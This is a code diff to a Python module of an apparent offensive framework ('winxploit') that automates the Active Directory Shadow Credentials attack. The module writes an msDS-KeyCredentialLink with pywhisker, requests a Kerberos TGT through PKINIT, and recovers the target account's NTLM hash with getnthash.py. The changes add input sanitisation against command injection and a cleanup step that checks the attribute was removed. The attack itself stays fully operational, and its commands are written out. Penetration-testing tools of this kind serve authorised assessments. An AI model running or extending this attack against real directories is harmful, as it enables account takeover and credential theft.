@@ -49,6 +49,8 @@ from __future__ import annotations
 
 import json
 import logging
+import os
+import re
 import uuid
 from datetime import UTC, datetime
 from typing import Any
@@ -68,6 +70,7 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 logger = logging.getLogger(__name__)
 
@@ -141,6 +144,7 @@ class ShadowCredentialsModule(BaseModule):
     _target_dn: str = ""
     _device_id: str = ""
     _key_file: str = ""
+    _cert_path: str = ""
     _domain: str = ""
     _rhost: str = ""
     _original_key_cred: str = ""
@@ -490,7 +494,11 @@ class ShadowCredentialsModule(BaseModule):
         )
 
     async def cleanup(self, session: Any) -> bool:
-        """Remove the added msDS-KeyCredentialLink and key files."""
+        """Remove the added msDS-KeyCredentialLink and key files.
+
+        After removal, verifies the attribute is actually cleared by
+        re-querying the target object.
+        """
         success = True
 
         # Remove the KeyCredentialLink from AD
@@ -509,14 +517,33 @@ class ShadowCredentialsModule(BaseModule):
                 if rc != 0 and "success" not in stdout.lower():
                     success = False
                 else:
-                    self._device_id = ""
+                    # Verify the attribute was actually cleared
+                    verify_cmd = self._build_pywhisker_cmd(
+                        self._rhost, self._domain,
+                        self.get_option("USERNAME"),
+                        self.get_option("PASSWORD"),
+                        self.get_option("NTLM_HASH"),
+                        self._target_dn,
+                        action="list",
+                    )
+                    verify_out, _, verify_rc = await self._exec(session, verify_cmd)
+                    if self._device_id in verify_out:
+                        logger.warning(
+                            "Shadow credential device %s still present after removal",
+                            self._device_id,
+                        )
+                        success = False
+                    else:
+                        self._device_id = ""
             except Exception:
                 success = False
 
         # Remove key file
         if self._key_file:
             try:
-                await self._exec(session, f"rm -f '{self._key_file}'")
+                safe_path = sanitize_command_arg(self._key_file)
+                await self._exec(session, f"rm -f '{safe_path}'")
+                await self._exec(session, f"rm -f '{safe_path}.pub'")
                 self._key_file = ""
             except Exception:
                 success = False
@@ -561,25 +588,64 @@ class ShadowCredentialsModule(BaseModule):
         key_file: str,
         key_size: int,
     ) -> dict[str, Any]:
-        """Generate an RSA key pair and save as PFX."""
+        """Generate an RSA key pair and save as PEM.
+
+        Uses in-process ``cryptography`` library when available to avoid
+        command injection via ``python3 -c``.  Falls back to a sanitized
+        shell command if the in-process generation fails.
+        """
+        # Attempt in-process generation first (preferred -- no shell)
+        try:
+            from cryptography.hazmat.primitives.asymmetric import rsa
+            from cryptography.hazmat.primitives import serialization
+
+            key = rsa.generate_private_key(
+                public_exponent=65537,
+                key_size=int(key_size),
+            )
+            pem = key.private_bytes(
+                encoding=serialization.Encoding.PEM,
+                format=serialization.PrivateFormat.PKCS8,
+                encryption_algorithm=serialization.NoEncryption(),
+            )
+
+            # Write key file locally
+            safe_path = os.path.abspath(key_file)
+            with open(safe_path, "wb") as f:
+                f.write(pem)
+
+            pub = key.public_key().public_bytes(
+                encoding=serialization.Encoding.PEM,
+                format=serialization.PublicFormat.SubjectPublicKeyInfo,
+            )
+            with open(f"{safe_path}.pub", "wb") as f:
+                f.write(pub)
+
+            return {"success": True}
+        except ImportError:
+            logger.debug("cryptography library not available locally, falling back to shell")
+        except Exception as exc:
+            logger.debug("In-process key generation failed: %s", exc)
+
+        # Fallback: shell out with sanitized arguments
+        safe_key_file = sanitize_command_arg(key_file)
+        safe_key_size = int(key_size)
         cmd = (
             f"python3 -c \""
             f"from cryptography.hazmat.primitives.asymmetric import rsa\n"
             f"from cryptography.hazmat.primitives import serialization\n"
-            f"from cryptography.hazmat.backends import default_backend\n"
             f"key = rsa.generate_private_key("
-            f"public_exponent=65537, key_size={key_size}, "
-            f"backend=default_backend())\n"
+            f"public_exponent=65537, key_size={safe_key_size})\n"
             f"pem = key.private_bytes("
             f"encoding=serialization.Encoding.PEM, "
             f"format=serialization.PrivateFormat.PKCS8, "
             f"encryption_algorithm=serialization.NoEncryption())\n"
-            f"with open('{key_file}', 'wb') as f:\n"
+            f"with open({repr(safe_key_file)}, 'wb') as f:\n"
             f"    f.write(pem)\n"
             f"pub = key.public_key().public_bytes("
             f"encoding=serialization.Encoding.PEM, "
             f"format=serialization.PublicFormat.SubjectPublicKeyInfo)\n"
-            f"with open('{key_file}.pub', 'wb') as f:\n"
+            f"with open({repr(safe_key_file + '.pub')}, 'wb') as f:\n"
             f"    f.write(pub)\n"
             f"print('KEY_GENERATED')\n"
             f"\""
@@ -607,16 +673,27 @@ class ShadowCredentialsModule(BaseModule):
         ntlm_hash: str | None,
         target_dn: str,
     ) -> bool | None:
-        """Check if target object supports msDS-KeyCredentialLink."""
+        """Check if target object supports msDS-KeyCredentialLink.
+
+        Uses ``repr()`` for Python string escaping and
+        ``sanitize_command_arg()`` to prevent command injection.
+        """
         base_dn = self._domain_to_base_dn(domain)
 
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_password = sanitize_command_arg(password or "")
+        safe_base_dn = sanitize_command_arg(base_dn)
+        safe_target_dn = sanitize_command_arg(target_dn)
+
         script = (
-            f"python3 -c \"\n"
+            f"python3 -c \""
             f"import ldap3, json\n"
-            f"s = ldap3.Server('{rhost}', port={ldap_port}, get_info=ldap3.ALL)\n"
-            f"c = ldap3.Connection(s, user='{domain}\\\\{username}', "
-            f"password='{password or ''}', auto_bind=True)\n"
-            f"c.search('{base_dn}', '(distinguishedName={target_dn})', "
+            f"s = ldap3.Server({repr(safe_rhost)}, port={int(ldap_port)}, get_info=ldap3.ALL)\n"
+            f"c = ldap3.Connection(s, user={repr(safe_domain + chr(92) + safe_username)}, "
+            f"password={repr(safe_password)}, auto_bind=True)\n"
+            f"c.search({repr(safe_base_dn)}, {repr('(distinguishedName=' + safe_target_dn + ')')}, "
             f"attributes=['msDS-KeyCredentialLink','objectClass'])\n"
             f"if c.entries:\n"
             f"    has_attr = hasattr(c.entries[0], 'msDS-KeyCredentialLink')\n"
@@ -680,15 +757,23 @@ class ShadowCredentialsModule(BaseModule):
         target_sam = self._extract_sam_from_dn(target_dn)
         ticket_path = key_file.replace(".pfx", ".ccache").replace(".pem", ".ccache")
 
+        safe_key_file = sanitize_command_arg(key_file)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_domain = sanitize_command_arg(domain)
+        safe_target_sam = sanitize_command_arg(target_sam)
+        safe_ticket_path = sanitize_command_arg(ticket_path)
+
         # Use PKINITtools gettgtpkinit.py
         cmd = (
-            f"gettgtpkinit.py -cert-pfx '{key_file}' "
-            f"-dc-ip {rhost} "
-            f"'{domain}/{target_sam}' '{ticket_path}'"
+            f"gettgtpkinit.py -cert-pfx '{safe_key_file}' "
+            f"-dc-ip {safe_rhost} "
+            f"'{safe_domain}/{safe_target_sam}' '{safe_ticket_path}'"
         )
         stdout, stderr, rc = await self._exec(session, cmd)
 
         if rc == 0 or "saving ticket" in stdout.lower() or "tgt" in stdout.lower():
+            # Save certificate to workspace for later PKINIT use
+            self._cert_path = key_file
             return {
                 "success": True,
                 "ticket_path": ticket_path,
@@ -711,16 +796,22 @@ class ShadowCredentialsModule(BaseModule):
         """Recover NTLM hash via UnPAC-the-Hash technique."""
         target_sam = self._extract_sam_from_dn(target_dn)
 
+        safe_key_file = sanitize_command_arg(key_file)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_domain = sanitize_command_arg(domain)
+        safe_target_sam = sanitize_command_arg(target_sam)
+
         # Use PKINITtools getnthash.py
         cmd = (
-            f"getnthash.py -key '{key_file}' "
-            f"-dc-ip {rhost} "
-            f"'{domain}/{target_sam}'"
+            f"getnthash.py -key '{safe_key_file}' "
+            f"-dc-ip {safe_rhost} "
+            f"'{safe_domain}/{safe_target_sam}'"
         )
 
         # Set KRB5CCNAME for the TGT
         if ticket_path:
-            cmd = f"KRB5CCNAME='{ticket_path}' {cmd}"
+            safe_ticket_path = sanitize_command_arg(ticket_path)
+            cmd = f"KRB5CCNAME='{safe_ticket_path}' {cmd}"
 
         stdout, stderr, rc = await self._exec(session, cmd)
 
@@ -763,34 +854,47 @@ class ShadowCredentialsModule(BaseModule):
         key_file: str = "",
         device_id: str = "",
     ) -> str:
-        """Build a pywhisker.py command string."""
+        """Build a pywhisker.py command string.
+
+        All user-supplied values are sanitized via
+        ``sanitize_command_arg()`` to prevent command injection.
+        """
         target_sam = self._extract_sam_from_dn(target_dn)
+
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_target_sam = sanitize_command_arg(target_sam)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_action = sanitize_command_arg(action)
 
         parts = [
             "pywhisker.py",
-            "-d", domain,
-            "-u", username,
-            "-t", target_sam,
-            "--action", action,
-            "--dc-ip", rhost,
+            "-d", safe_domain,
+            "-u", safe_username,
+            "-t", safe_target_sam,
+            "--action", safe_action,
+            "--dc-ip", safe_rhost,
         ]
 
         if password:
-            parts.extend(["-p", password])
+            safe_password = sanitize_command_arg(password)
+            parts.extend(["-p", safe_password])
         if ntlm_hash:
-            parts.extend(["--hashes", self._normalize_ntlm_hash(ntlm_hash)])
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            parts.extend(["--hashes", self._normalize_ntlm_hash(safe_hash)])
 
         if action == "add" and key_file:
-            parts.extend(["--filename", key_file])
+            safe_key_file = sanitize_command_arg(key_file)
+            parts.extend(["--filename", safe_key_file])
         if action == "remove" and device_id:
-            parts.extend(["--device-id", device_id])
+            safe_device_id = sanitize_command_arg(device_id)
+            parts.extend(["--device-id", safe_device_id])
 
         return " ".join(parts)
 
     @staticmethod
     def _extract_sam_from_dn(dn: str) -> str:
         """Extract sAMAccountName (CN) from a Distinguished Name."""
-        import re
         match = re.match(r"CN=([^,]+)", dn, re.IGNORECASE)
         if match:
             name = match.group(1)
